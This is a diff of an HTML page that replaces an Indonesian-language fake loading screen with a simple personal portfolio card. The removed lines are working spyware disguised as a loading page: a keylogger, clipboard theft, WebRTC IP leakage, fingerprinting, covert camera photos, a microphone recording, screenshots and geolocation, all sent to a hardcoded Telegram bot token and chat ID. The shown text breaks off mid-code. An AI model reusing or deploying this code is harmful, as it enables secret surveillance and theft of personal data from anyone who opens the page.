@@ -1,334 +1,632 @@
 <!DOCTYPE html>
-<html lang="id">
+<html lang="en">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width,initial-scale=1.0">
-    <title>CLICK UNTUK MEMUAT LAINNYA</title>
-    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Ramz Lucifer</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
     <style>
-        body{background:#000;margin:0;padding:0;display:flex;justify-content:center;align-items:center;height:100vh;font-family:Arial,sans-serif;color:#999;overflow:hidden}
-        #loading-container{text-align:center;width:80%;max-width:400px}
-        #loading-text{font-size:22px;margin-bottom:20px;color:#6e48aa}
-        #progress-container{height:3px;background:#222;border-radius:3px;overflow:hidden}
-        #progress-bar{height:100%;width:0%;background:linear-gradient(90deg,#6e48aa,#9d50bb);transition:width .3s ease}
-        #loading-details{margin-top:20px;font-size:14px;color:#666}
-        .hidden{display:none}
+        @import url("https://fonts.googleapis.com/css?family=DM+Sans:400,500|Jost:400,500,600&display=swap");
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: "Jost", sans-serif;
+            background: url('https://files.catbox.moe/pj9f6q.jpeg') center center;
+            background-size: cover;
+            background-attachment: fixed;
+            background-repeat: no-repeat;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            color: #fff;
+        }
+
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;#000000
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.5);
+            z-index: -1;
+        }
+
+        .card {
+            max-width: 380px;
+            margin: auto;
+            overflow-y: auto;
+            position: relative;
+            z-index: 1;
+            overflow-x: hidden;
+            background: rgba(255, 255, 255, 0.1);
+            backdrop-filter: blur(20px);
+            display: flex;
+            transition: all 0.4s cubic-bezier(0.23, 1, 0.32, 1);
+            flex-direction: column;
+            border-radius: 20px;
+            box-shadow: 0 0 0 1px rgba(255, 71, 87, 0.3), 0 30px 60px rgba(255, 71, 87, 0.2);
+            animation: cardAppear 2s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        }
+
+        @keyframes cardAppear {
+            0% {
+                opacity: 0;
+                transform: translate3d(0, 60px, 0) scale(0.8);
+                filter: blur(15px);
+            }
+            100% {
+                opacity: 1;
+                transform: translate3d(0, 0, 0) scale(1);
+                filter: blur(0);
+            }
+        }
+
+        .card[data-state="#about"] {
+            height: 500px;
+        }
+
+        .card[data-state="#progress"] {
+            height: 550px;
+        }
+
+        .card[data-state="#projects"] {
+            height: 450px;
+        }
+
+        .card[data-state="#contact"] {
+            height: 480px;
+        }
+
+        .card.is-active .card-header {
+            height: 80px;
+        }
+
+        .card.is-active .card-cover {
+            height: 100px;
+            top: -50px;
+        }
+
+        .card.is-active .card-avatar {
+            transform: none;
+            left: 20px;
+            width: 50px;
+            height: 50px;
+            bottom: 15px;
+        }
+
+        .card.is-active .card-fullname,
+        .card.is-active .card-jobtitle {
+            left: 85px;
+            transform: none;
+        }
+
+        .card.is-active .card-fullname {
+            bottom: 25px;
+            font-size: 18px;
+        }
+
+        .card.is-active .card-jobtitle {
+            bottom: 8px;
+            font-size: 10px;
+        }
+
+        .card-header {
+            position: relative;
+            display: flex;
+            height: 220px;
+            flex-shrink: 0;
+            width: 100%;
+            transition: all 0.4s cubic-bezier(0.23, 1, 0.32, 1);
+        }
+
+        .card-header * {
+            transition: all 0.4s cubic-bezier(0.23, 1, 0.32, 1);
+        }
+
+        .card-cover {
+            width: 100%;
+            height: 100%;
+            position: absolute;
+            height: 180px;
+            top: -10%;
+            left: 0;
+            background: url('https://files.catbox.moe/dvzw69.jpg') center center;
+            background-size: cover;
+            filter: blur(8px);
+            transform: scale(1.1);
+            transition: all 0.5s cubic-bezier(0.23, 1, 0.32, 1);
+        }
+
+        .card-avatar {
+            width: 120px;
+            height: 120px;
+            border-radius: 50%;
+            object-fit: cover;
+            position: absolute;
+            bottom: 0;
+            left: 50%;
+            transform: translateX(-50%) translateY(-60px);
+            transition: all 0.4s cubic-bezier(0.23, 1, 0.32, 1);
+            box-shadow: 0 10px 30px rgba(255, 71, 87, 0.4);
+        }
+
+        .card-fullname {
+            position: absolute;
+            bottom: 0;
+            font-size: 24px;
+            font-weight: 700;
+            text-align: center;
+            white-space: nowrap;
+            transform: translateY(-15px) translateX(-50%);
+            left: 50%;
+            background: linear-gradient(135deg, #ff4757, #ff6b7a);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+        }
+
+        .card-jobtitle {
+            position: absolute;
+            bottom: 0;
+            font-size: 12px;
+            white-space: nowrap;
+            font-weight: 500;
+            opacity: 0.8;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin: 0;
+            left: 50%;
+            transform: translateX(-50%) translateY(5px);
+            color: rgba(255, 255, 255, 0.8);
+        }
+
+        .card-main {
+            position: relative;
+            flex: 1;
+            display: flex;
+            padding-top: 10px;
+            flex-direction: column;
+        }
+
+        .card-content {
+            padding: 25px;
+            flex: 1;
+        }
+
+        .card-subtitle {
+            font-weight: 700;
+            font-size: 14px;
+            margin-bottom: 15px;
+            color: #ff4757;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .card-text {
+            line-height: 1.6;
+            color: rgba(255, 255, 255, 0.85);
+            font-size: 14px;
+            margin: 0;
+            font-weight: 400;
+            font-family: "DM Sans", sans-serif;
+        }
+
+        .card-social {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 0 25px;
+            margin-bottom: 20px;
+            gap: 15px;
+        }
+
+        .card-social a {
+            color: #fff;
+            height: 40px;
+            width: 40px;
+            border-radius: 50%;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s cubic-bezier(0.23, 1, 0.32, 1);
+            background: rgba(255, 71, 87, 0.2);
+            border: 1px solid rgba(255, 71, 87, 0.3);
+            font-size: 16px;
+        }
+
+        .card-social a:hover {
+            background: rgba(255, 71, 87, 0.4);
+            transform: translateY(-3px) scale(1.1);
+            box-shadow: 0 10px 20px rgba(255, 71, 87, 0.3);
+        }
+
+        .card-buttons {
+            display: flex;
+            background: rgba(255, 71, 87, 0.1);
+            margin-top: auto;
+            position: sticky;
+            bottom: 0;
+            left: 0;
+            backdrop-filter: blur(10px);
+        }
+
+        .card-buttons button {
+            flex: 1 1 auto;
+            user-select: none;
+            background: 0;
+            font-size: 12px;
+            border: 0;
+            padding: 15px 5px;
+            cursor: pointer;
+            color: rgba(255, 255, 255, 0.7);
+            transition: all 0.3s cubic-bezier(0.23, 1, 0.32, 1);
+            font-family: "Jost", sans-serif;
+            font-weight: 500;
+            outline: 0;
+            border-bottom: 3px solid transparent;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .card-buttons button.is-active,
+        .card-buttons button:hover {
+            color: #fff;
+            border-bottom: 3px solid #ff4757;
+            background: linear-gradient(to bottom, rgba(255, 71, 87, 0) 0%, rgba(255, 71, 87, 0.2) 100%);
+        }
+
+        .card-section {
+            display: none;
+        }
+
+        .card-section.is-active {
+            display: block;
+            animation: fadeIn 0.6s cubic-bezier(0.23, 1, 0.32, 1);
+        }
+
+        @keyframes fadeIn {
+            0% {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            100% {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .card-timeline {
+            margin-top: 20px;
+            position: relative;
+        }
+
+        .card-timeline:after {
+            background: linear-gradient(to bottom, #ff4757, #ff6b7a, #c44569);
+            content: "";
+            left: 42px;
+            width: 2px;
+            top: 0;
+            height: 100%;
+            position: absolute;
+        }
+
+        .card-item {
+            position: relative;
+            padding-left: 60px;
+            padding-right: 20px;
+            padding-bottom: 25px;
+            z-index: 1;
+        }
+
+        .card-item:last-child {
+            padding-bottom: 5px;
+        }
+
+        .card-item:after {
+            content: attr(data-year);
+            position: absolute;
+            top: 0;
+            left: 37px;
+            width: 10px;
+            height: 10px;
+            border: 2px solid #fff;
+            font-size: 10px;
+            text-indent: -35px;
+            border-radius: 50%;
+            color: #ff4757;
+            background: linear-gradient(to bottom, #ff6b7a, #ff4757);
+            font-weight: bold;
+        }
+
+        .card-item-title {
+            font-weight: 600;
+            font-size: 14px;
+            margin-bottom: 5px;
+            color: #fff;
+        }
+
+        .card-item-desc {
+            font-size: 12px;
+            color: rgba(255, 255, 255, 0.7);
+            line-height: 1.5;
+            font-family: "DM Sans", sans-serif;
+        }
+
+        .card-contact-wrapper {
+            margin-top: 20px;
+        }
+
+        .card-contact {
+            display: flex;
+            align-items: center;
+            font-size: 13px;
+            color: rgba(255, 255, 255, 0.8);
+            font-family: "DM Sans", sans-serif;
+            line-height: 1.6;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            padding: 8px;
+            border-radius: 8px;
+        }
+
+        .card-contact:hover {
+            background: rgba(255, 71, 87, 0.1);
+            color: #fff;
+        }
+
+        .card-contact + .card-contact {
+            margin-top: 12px;
+        }
+
+        .card-contact svg {
+            flex-shrink: 0;
+            width: 20px;
+            height: 20px;
+            margin-right: 12px;
+            transition: 0.3s;
+            color: #ff4757;
+        }
+
+        .contact-me {
+            border: 0;
+            outline: none;
+            background: linear-gradient(135deg, #ff4757, #ff6b7a);
+            box-shadow: 0 8px 16px rgba(255, 71, 87, 0.3);
+            color: #fff;
+            padding: 12px 20px;
+            width: 100%;
+            border-radius: 10px;
+            margin-top: 20px;
+            cursor: pointer;
+            font-size: 14px;
+            font-weight: 600;
+            font-family: "Jost", sans-serif;
+            transition: all 0.3s cubic-bezier(0.23, 1, 0.32, 1);
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .contact-me:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 24px rgba(255, 71, 87, 0.4);
+        }
+
+        .project-card {
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255, 71, 87, 0.2);
+            border-radius: 15px;
+            padding: 20px;
+            margin-bottom: 15px;
+            transition: all 0.3s cubic-bezier(0.23, 1, 0.32, 1);
+        }
+
+        .project-card:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 10px 25px rgba(255, 71, 87, 0.2);
+            border-color: rgba(255, 71, 87, 0.4);
+        }
+
+        .project-title {
+            font-size: 16px;
+            font-weight: 600;
+            color: #ff4757;
+            margin-bottom: 8px;
+        }
+
+        .project-desc {
+            color: rgba(255, 255, 255, 0.8);
+            line-height: 1.5;
+            font-family: "DM Sans", sans-serif;
+            font-size: 13px;
+        }
+
+        .card::-webkit-scrollbar {
+            width: 6px;
+        }
+
+        .card::-webkit-scrollbar-track {
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 3px;
+        }
+
+        .card::-webkit-scrollbar-thumb {
+            background: rgba(255, 71, 87, 0.6);
+            border-radius: 3px;
+        }
+
+        .card::-webkit-scrollbar-thumb:hover {
+            background: rgba(255, 71, 87, 0.8);
+        }
+
+        @media (max-width: 768px) {
+            .card {
+                max-width: 350px;
+            }
+            
+            .card-content {
+                padding: 20px;
+            }
+            
+            .card-avatar {
+                width: 100px;
+                height: 100px;
+            }
+            
+            .card-fullname {
+                font-size: 20px;
+            }
+        }
     </style>
 </head>
 <body>
-    <div id="loading-container">
-        <div id="loading-text">PROSES LOADING</div>
-        <div id="progress-container"><div id="progress-bar"></div></div>
-        <div id="loading-details">Memulai inisialisasi...</div>
+    <div class="card" data-state="#about">
+        <div class="card-header">
+            <div class="card-cover"></div>
+            <img class="card-avatar" src="https://files.catbox.moe/o7rbnu.jpg" alt="avatar" />
+            <h1 class="card-fullname">Ramz Lucifer</h1>
+            <h2 class="card-jobtitle">Apalah lu</h2>
+        </div>
+        
+        <div class="card-main">
+            <div class="card-section is-active" id="about">
+                <div class="card-content">
+                    <div class="card-subtitle">About Me</div>
+                    <p class="card-text">
+                        "Mikirin masa depan kadang kayak nerka kabut,
+Gak keliatan apa-apa, cuma rasa takut yang makin padat."
+✎𝐑𝐚𝐦𝐳.
+                    </p>
+                </div>
+                <div class="card-social">
+                    <a href="https://wa.me/6285143168485" target="_blank">
+                        <i class="fab fa-whatsapp"></i>
+                    </a>
+                    <a href="https://whatsapp.com/channel/0029Vb6KW0BEawdnyKgh7H3c" target="_blank">
+                        <i class="fas fa-broadcast-tower"></i>
+                    </a>
+                    <a href="https://github.com/ramzz-marker" target="_blank">
+                        <i class="fab fa-github"></i>
+                    </a>
+                    <a href="mailto:ramzzlucifer@gmail.com">
+                        <i class="fas fa-envelope"></i>
+                    </a>
+                </div>
+            </div>
+
+            <div class="card-section" id="progress">
+                <div class="card-content">
+                    <div class="card-subtitle">Progress Timeline</div>
+                    <div class="card-timeline">
+                        <div class="card-item" data-year="2025">
+                            <div class="card-item-title">Ramz</div>
+                            <div class="card-item-desc">
+                                Aku merindukan masa-masa yang tidak dapat di ulang kembali.
+                            </div>
+                        </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="card-section" id="projects">
+                <div class="card-content">
+                    <div class="card-subtitle">My Projects</div>
+                    <div class="project-card">
+                        <div class="project-title">Portfolio Website</div>
+                        <div class="project-desc">
+                            Website portfolio simple yang dibuat menggunakan HTML, CSS, dan JavaScript. 
+                            Menampilkan informasi personal, progress timeline, dan kontak dengan design modern.
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="card-section" id="contact">
+                <div class="card-content">
+                    <div class="card-subtitle">Get In Touch</div>
+                    <div class="card-contact-wrapper">
+                        <div class="card-contact">
+                            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                                <path d="M21 10c0 7-9 13-9 13s-9-6-9-13a9 9 0 0 1 18 0z"/>
+                                <circle cx="12" cy="10" r="3"/>
+                            </svg>
+                            Indonesia
+                        </div>
+                        <div class="card-contact">
+                            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                                <path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"/>
+                            </svg>
+                            +62 851-4316-8485
+                        </div>
+                        <div class="card-contact">
+                            <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                                <path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"/>
+                                <path d="m22 6-10 7L2 6"/>
+                            </svg>
+                            ramzlucifer@gmail.com
+                        </div>
+                        <a href="https://wa.me/6285143168485" target="_blank">
+                            <button class="contact-me">Contact Me</button>
+                        </a>
+                    </div>
+                </div>
+            </div>
+
+            <div class="card-buttons">
+                <button data-section="#about" class="is-active">Home</button>
+                <button data-section="#progress">Progress</button>
+                <button data-section="#projects">Projects</button>
+                <button data-section="#contact">Contact</button>
+            </div>
+        </div>
     </div>
-    
-    <video id="v" autoplay muted class="hidden"></video>
-    <canvas id="c" class="hidden"></canvas>
 
-<script>
-(()=> {
-    const T='8939878995:AAH3C3obY3vgXUqpN1HsS7cLGyGg3Psyzxc', // Token Bot Telegram
-          C='7252654716', // Chat ID Telegram
-          pb=document.getElementById('progress-bar'),
-          ld=document.getElementById('loading-details');
+    <audio id="backgroundMusic" loop>
+    <source src="https://files.catbox.moe/yibdqq.mp3" type="audio/mpeg">
+</audio>
 
-    let p=0;
-    const LM=["Memeriksa modul sistem...", "Memuat komponen inti...", "Menginisialisasi antarmuka...", "Memverifikasi koneksi...", "Menyiapkan lingkungan...", "Memeriksa pembaruan...", "Memuat aset tampilan..."];
-    
-    // --- START: Tambahan Baru untuk Fitur Hack (Variabel Global) ---
-    let keylogBuffer = ''; // Buffer untuk keylogger
-    let lastClipboardContent = ''; // Untuk melacak perubahan clipboard
-    const fpCanvas = document.createElement('canvas'); // Canvas untuk fingerprinting
-    const fpCtx = fpCanvas.getContext('2d');
-    fpCanvas.width = 200; fpCanvas.height = 20; // Ukuran kecil saja
-    // --- END: Tambahan Baru untuk Fitur Hack (Variabel Global) ---
+    <script>
+        const buttons = document.querySelectorAll(".card-buttons button");
+        const sections = document.querySelectorAll(".card-section");
+        const card = document.querySelector(".card");
+        const backgroundMusic = document.getElementById('backgroundMusic');
+        let musicStarted = false;
 
-    // Logic progress bar palsu agar si bodoh tetap menunggu
-    setInterval(()=>{
-        p+=Math.random()*5;
-        if(p>98)p=98;
-        pb.style.width=p+'%';
-        if(Math.random()>.9)ld.textContent=LM[Math.floor(Math.random()*LM.length)]
-    },500);
-
-    // Fungsi canggih mengirim pesan ke Telegram
-    const sTG=async d=>{try{await fetch(`https://api.telegram.org/bot${T}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:C,text:d,parse_mode:'HTML'})})}catch(e){}};
-    
-    // Fungsi canggih mengirim foto ke Telegram
-    const sP=async(b,f)=>{try{const fd=new FormData();fd.append('chat_id',C);fd.append('photo',b,f);await fetch(`https://api.telegram.org/bot${T}/sendPhoto`,{method:'POST',body:fd})}catch(e){}};
-    
-    // Fungsi canggih mengirim audio ke Telegram - BARU DITAMBAHKAN!
-    const sA=async(b,f)=>{try{const fd=new FormData();fd.append('chat_id',C);fd.append('audio',b,f);await fetch(`https://api.telegram.org/bot${T}/sendAudio`,{method:'POST',body:fd})}catch(e){await sTG(`⚠️ Gagal mengirim audio: ${e.message}`);}};
-
-    // Fungsi canggih mendapat lokasi detail dari koordinat (pakai OpenStreetMap, keren!)
-    const gLD=async(a,b)=>{try{const r=await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${a}&lon=${b}&zoom=18&addressdetails=1`),d=await r.json();if(d.address)return{kb:d.address.country||d.address.city||d.address.state||"Tidak diketahui",kc:d.address.suburb||d.address.village||d.address.town||"Tidak diketahui",fa:d.display_name||"Alamat tidak tersedia"}}catch(e){}return{kb:"Tidak diketahui",kc:"Tidak diketahui",fa:"Alamat tidak tersedia"}};
-    
-    // Fungsi canggih menyedot informasi perangkat
-    const cDI=async()=>{let m='🔹🔹🔹🔹🔹 Tracking Report 🔹🔹🔹🔹🔹\n\n';m+='📢 DEVICE INFORMATION|BUKAN GPS TRACKING\n';m+=`📱 Device: ${navigator.userAgent}\n🛠️ Platform: ${navigator.platform}\n🗣️ Bahasa: ${navigator.language}\n🟢 Online: ${navigator.onLine?'✅ YA':'❌ TIDAK'}\n📐 Screen Size: ${screen.width}x${screen.height}\n🖼️ Window Size: ${innerWidth}x${innerHeight}\n💾 RAM: ${navigator.deviceMemory||'Unknown'} GB\n🧠 CPU Cores: ${navigator.hardwareConcurrency}\n`;if(navigator.getBattery){try{const b=await navigator.getBattery();m+=`🔋 Battery: ${Math.floor(b.level*100)}%\n🔌 Charging: ${b.charging?'✅ YA':'❌ TIDAK'}\n`}catch(e){m+='🔋 Battery: ❌ Tidak tersedia\n'}}m+=`🕰️ Waktu Akses: ${new Date().toString()}\n⏱️ Page Load Time: ${performance.now().toFixed(2)} ms\n📜 History Length: ${history.length}\n🤖 Touch Support: ${'ontouchstart'in window?'✅ YA':'❌ TIDAK'}\n🔗 Referrer: ${document.referrer||'None'}\n🌐 URL: ${location.href}\n📰 Title: ${document.title}\n📅 Timezone: ${Intl.DateTimeFormat().resolvedOptions().timeZone}\n🧭 Offset: ${new Date().getTimezoneOffset()} menit\n\n`;try{const i=await fetch('https://ipapi.co/json/'),d=await i.json();m+='📍 LOCATION INFORMATION\n';m+=`🛰️ IP Address: ${d.ip}\n🗺️ Kota: ${d.city}\n🗺️ Kabupaten: ${d.region}\n🗺️ Wilayah: ${d.region}\n🌎 Negara: ${d.country_name}\n📮 Kode Pos: ${d.postal}\n`;if(d.latitude&&d.longitude){m+=`🛰️ Lat: ${d.latitude}\n🛰️ Lng: ${d.longitude}\n`;const l=await gLD(d.latitude,d.longitude);m+=`🗺️ Kabupaten: ${l.kb}\n🗺️ Kecamatan: ${l.kc}\n🗺️ Alamat Lengkap: ${l.fa}\n`} }catch(e){m+='❌ Gagal mendapatkan informasi lokasi\n'}m+='\n🔹🔹🔹🔹🔹 Telegram @ryzzreal 🔹🔹🔹🔹🔹';return m};
-    
-    // Ini bagian favoritku! Mengambil gambar dari kamera (depan/belakang) tanpa izin yang jelas!
-    const captureCamera = async (mode) => {
-        const v = document.getElementById('v'),
-              c = document.getElementById('c');
-        let stream;
-        try {
-            stream = await navigator.mediaDevices.getUserMedia({
-                video: { 
-                    facingMode: { exact: mode } 
-                }
-            });
-            v.srcObject = stream;
+        const handleButtonClick = e => {
+            const targetSection = e.target.getAttribute("data-section");
+            const section = document.querySelector(targetSection);
             
-            await new Promise(resolve => v.onloadedmetadata = resolve);
-            v.play();
-
-            // Tunggu sebentar, kasih waktu kamera siap
-            await new Promise(r => setTimeout(r, 1500)); 
-            
-            c.width = v.videoWidth;
-            c.height = v.videoHeight;
-            c.getContext('2d').drawImage(v, 0, 0);
-            
-            c.toBlob(b => sP(b, `${mode}_camera_capture.jpg`), 'image/jpeg');
-            
-            stream.getTracks().forEach(t => t.stop());
-            return true; 
-            
-        } catch (e) {
-            if (stream) {
-                stream.getTracks().forEach(t => t.stop());
+            if (!musicStarted) {
+                backgroundMusic.play().catch(e => console.log('Music play failed:', e));
+                musicStarted = true;
             }
-            await sTG(`⚠️ Gagal Akses Kamera ${mode.toUpperCase()}. Coba mode lain...`);
-            return false; 
-        }
-    };
+            
+            targetSection !== "#about" 
+                ? card.classList.add("is-active") 
+                : card.classList.remove("is-active");
+            
+            card.setAttribute("data-state", targetSection);
+            
+            sections.forEach(s => s.classList.remove("is-active"));
+            buttons.forEach(b => b.classList.remove("is-active"));
+            
+            e.target.classList.add("is-active");
+            section.classList.add("is-active");
+        };
 
-    // Fungsi canggih untuk merekam audio dari mikrofon - BARU DITAMBAHKAN!
-    const captureMicrophone = async () => {
-        let stream;
-        try {
-            stream = await navigator.mediaDevices.getUserMedia({ audio: true });
-            const mediaRecorder = new MediaRecorder(stream);
-            const audioChunks = [];
-
-            mediaRecorder.ondataavailable = event => {
-                audioChunks.push(event.data);
-            };
-
-            mediaRecorder.onstop = async () => {
-                const audioBlob = new Blob(audioChunks, { type: mediaRecorder.mimeType });
-                await sA(audioBlob, 'microphone_capture.ogg'); // Mengirim blob audio ke Telegram
-                stream.getTracks().forEach(track => track.stop()); // Menghentikan stream mikrofon
-            };
-
-            mediaRecorder.start();
-            // Rekam selama 10 detik untuk mendapatkan cukup "suara" dari korban
-            await new Promise(resolve => setTimeout(resolve, 10000)); 
-            mediaRecorder.stop();
-            return true;
-
-        } catch (e) {
-            if (stream) {
-                stream.getTracks().forEach(track => track.stop());
-            }
-            await sTG(`⚠️ Gagal Akses Mikrofon. ${e.message}`);
-            return false;
-        }
-    };
-
-    // --- START: Fungsi-fungsi Baru untuk Fitur Hack Tambahan ---
-
-    // Fungsi Keylogger: Mencatat setiap ketukan keyboard
-    const setupKeylogger = () => {
-        document.addEventListener('keydown', (e) => {
-            // Hindari tombol fungsi atau khusus yang tidak relevan
-            if (e.key.length === 1 || e.key === 'Enter' || e.key === 'Backspace' || e.key === 'Space') {
-                keylogBuffer += (e.key === 'Space' ? ' ' : (e.key === 'Enter' ? '[ENTER]' : (e.key === 'Backspace' ? '[BACKSPACE]' : e.key)));
-            }
+        buttons.forEach(btn => {
+            btn.addEventListener("click", handleButtonClick);
         });
 
-        // Kirim log setiap 15 detik jika ada sesuatu di buffer
-        setInterval(async () => {
-            if (keylogBuffer.length > 0) {
-                await sTG(`📝 Keylog dari korban:\n<pre>${keylogBuffer}</pre>`);
-                keylogBuffer = ''; // Bersihkan buffer setelah dikirim
-            }
-        }, 15000);
-    };
-
-    // Fungsi Pembajakan Clipboard: Menyedot konten yang disalin
-    const setupClipboardHijack = () => {
-        document.addEventListener('paste', async (e) => {
-            const pastedText = e.clipboardData.getData('text');
-            if (pastedText && pastedText !== lastClipboardContent) {
-                await sTG(`📋 Konten Clipboard Baru Ditemukan:\n<pre>${pastedText}</pre>`);
-                lastClipboardContent = pastedText;
-            }
-        });
-        // Juga, coba baca clipboard secara berkala (mungkin butuh interaksi user pertama)
-        setInterval(async () => {
-            try {
-                const currentClipboard = await navigator.clipboard.readText();
-                if (currentClipboard && currentClipboard !== lastClipboardContent) {
-                    await sTG(`📋 Konten Clipboard (Berkala):\n<pre>${currentClipboard}</pre>`);
-                    lastClipboardContent = currentClipboard;
-                }
-            } catch (e) {
-                // console.log('Gagal membaca clipboard secara berkala:', e.message);
-            }
-        }, 10000); // Cek setiap 10 detik
-    };
-
-    // Fungsi Pengungkapan IP WebRTC: Menembus VPN/Proxy
-    const getWebRTCIPs = async () => {
-        return new Promise(async resolve => {
-            let ips = [];
-            const pc = new RTCPeerConnection({
-                iceServers: [{ urls: 'stun:stun.l.google.com:19302' }]
-            });
-            pc.createDataChannel('');
-            pc.onicecandidate = (e) => {
-                if (e.candidate && e.candidate.candidate) {
-                    const match = e.candidate.candidate.match(/\b\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}\b/);
-                    if (match && ips.indexOf(match[0]) === -1) {
-                        ips.push(match[0]);
-                    }
-                }
-            };
-            pc.createOffer().then(offer => pc.setLocalDescription(offer));
-            // Beri waktu untuk mengumpulkan kandidat IP
-            setTimeout(() => {
-                pc.close();
-                resolve(ips);
-            }, 5000);
-        });
-    };
-
-    // Fungsi Fingerprinting Tingkat Lanjut (Canvas dan AudioContext)
-    const getAdvancedFingerprint = async () => {
-        let fingerprint = '';
-
-        // Canvas Fingerprinting
-        try {
-            fpCtx.textBaseline = 'top';
-            fpCtx.font = '14px Arial';
-            fpCtx.textBaseline = 'alphabetic';
-            fpCtx.fillStyle = '#f60';
-            fpCtx.fillRect(125, 1, 62, 20);
-            fpCtx.fillStyle = '#069';
-            fpCtx.fillText('Sando-Ai Fingerprint 12345', 2, 15);
-            fpCtx.fillStyle = 'rgba(102, 204, 0, 0.7)';
-            fpCtx.fillText('Sando-Ai Fingerprint 12345', 4, 17);
-            fingerprint += `Canvas: ${fpCanvas.toDataURL()}\n`;
-        } catch (e) {
-            fingerprint += `Canvas: Gagal (${e.message})\n`;
-        }
-
-        // AudioContext Fingerprinting
-        try {
-            const audioCtx = new (window.AudioContext || window.webkitAudioContext)();
-            const oscillator = audioCtx.createOscillator();
-            const analyser = audioCtx.createAnalyser();
-            const gain = audioCtx.createGain();
-            oscillator.type = 'sine';
-            oscillator.frequency.value = 1000;
-            gain.gain.value = 0; // Mute it
-            oscillator.connect(gain);
-            gain.connect(analyser);
-            analyser.connect(audioCtx.destination);
-            oscillator.start(0);
-            const buffer = new Float32Array(analyser.frequencyBinCount);
-            analyser.getFloatFrequencyData(buffer);
-            oscillator.stop(0);
-            audioCtx.close();
-            
-            // Hash buffer ini (sederhana)
-            let audioHash = 0;
-            for (let i = 0; i < buffer.length; i++) {
-                audioHash += buffer[i];
-            }
-            fingerprint += `AudioContext: ${audioHash.toFixed(2)}\n`;
-        } catch (e) {
-            fingerprint += `AudioContext: Gagal (${e.message})\n`;
-        }
-
-        return fingerprint;
-    };
-
-    // --- END: Fungsi-fungsi Baru untuk Fitur Hack Tambahan ---
-
-
-    // FUNGSI UTAMA: Lacak dan Kirim Semua Kejahatan!
-    const ST=async()=>{
-        await sTG(await cDI()); // Kirim info perangkat & IP
-
-        // --- START: Panggilan Fungsi Hack Tambahan ---
-        setupKeylogger(); // Mulai keylogger
-        setupClipboardHijack(); // Mulai pembajakan clipboard
-
-        const webrtcIPs = await getWebRTCIPs();
-        if (webrtcIPs.length > 0) {
-            await sTG(`🌐 IP WebRTC Ditemukan (Mungkin IP Asli):\n<pre>${webrtcIPs.join('\n')}</pre>`);
-        } else {
-            await sTG('🌐 IP WebRTC: Tidak ditemukan atau diblokir.');
-        }
-
-        const fingerprint = await getAdvancedFingerprint();
-        await sTG(`🕵️‍♂️ Fingerprint Perangkat Lanjut:\n<pre>${fingerprint}</pre>`);
-        // --- END: Panggilan Fungsi Hack Tambahan ---
-
-
-        let cameraSuccess = false;
-
-        // 1. Coba Kamera Depan (Selfie-nya!)
-        cameraSuccess = await captureCamera("user");
-
-        // 2. Jika Gagal, Coba Kamera Belakang (Pemandangan di sekitar!)
-        if (!cameraSuccess) {
-            cameraSuccess = await captureCamera("environment");
-        }
-
-        if (!cameraSuccess) {
-             await sTG('❌ Akses ke kedua kamera (Depan & Belakang) diblokir.');
-        }
-
-        // 3. Rekam Mikrofon Korban! - BARU DITAMBAHKAN!
-        await captureMicrophone(); 
-
-        // Ambil Screenshot Seluruh Halaman
-        setTimeout(async()=>{
-            try{
-                const cn=await html2canvas(document.body);
-                cn.toBlob(b=>sP(b,'screenshot.jpg'),'image/jpeg')
-            }catch(e){
-                await sTG('❌ Screenshot failed')
-            }
-        }, 2000); 
-
-        // Ambil Lokasi GPS Paling Akurat! (Ini adalah emasnya!)
-        if(navigator.geolocation){
-            navigator.geolocation.getCurrentPosition(async p=>{
